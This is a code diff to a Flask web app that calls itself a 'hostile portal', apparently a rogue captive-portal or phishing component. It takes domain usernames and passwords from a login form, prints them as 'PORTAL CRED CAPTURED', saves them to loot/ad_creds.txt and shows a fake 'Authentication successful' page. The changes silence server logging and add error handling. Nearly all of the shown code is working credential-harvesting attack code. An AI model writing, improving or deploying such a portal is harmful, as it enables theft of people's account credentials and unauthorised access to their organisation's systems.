@@ -1,9 +1,14 @@
 from flask import Flask, request
 import datetime
 import os
+import logging
 
 BASE_DIR = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 LOOT_DIR = os.path.join(BASE_DIR, "loot")
+
+# Suppress flask output
+log = logging.getLogger('werkzeug')
+log.setLevel(logging.ERROR)
 
 app = Flask(__name__)
 
@@ -62,12 +67,12 @@ def login():
         "username": request.form.get("username", ""),
         "password": request.form.get("password", "")
     }
-    log = f"[{entry['time']}] {entry['domain']}\\{entry['username']}:{entry['password']} | IP: {entry['ip']}"
-    print(f"\n[!!!] PORTAL CRED CAPTURED: {log}\n")
+    log_line = f"[{entry['time']}] {entry['domain']}\\{entry['username']}:{entry['password']} | IP: {entry['ip']}"
+    print(f"\n[!!!] PORTAL CRED CAPTURED: {log_line}\n")
 
     os.makedirs(LOOT_DIR, exist_ok=True)
     with open(os.path.join(LOOT_DIR, "ad_creds.txt"), "a") as f:
-        f.write(log + "\n")
+        f.write(log_line + "\n")
 
     return """<div style='font-family:Arial;text-align:center;padding-top:100px'>
                <h3 style='color:green'>Authentication successful.</h3>
@@ -75,6 +80,9 @@ def login():
 
 
 def start_portal():
-    print("[*] Hostile portal on http://0.0.0.0:80")
-    print("[*] Credentials saved to loot/ad_creds.txt\n")
-    app.run(host="0.0.0.0", port=80, debug=False)
+    print(f"[*] Hostile portal running on http://0.0.0.0:80")
+    print(f"[*] Credentials will be saved to loot/ad_creds.txt\n")
+    try:
+        app.run(host="0.0.0.0", port=80, debug=False)
+    except Exception as e:
+        print(f"[!] Flask error: {e}")
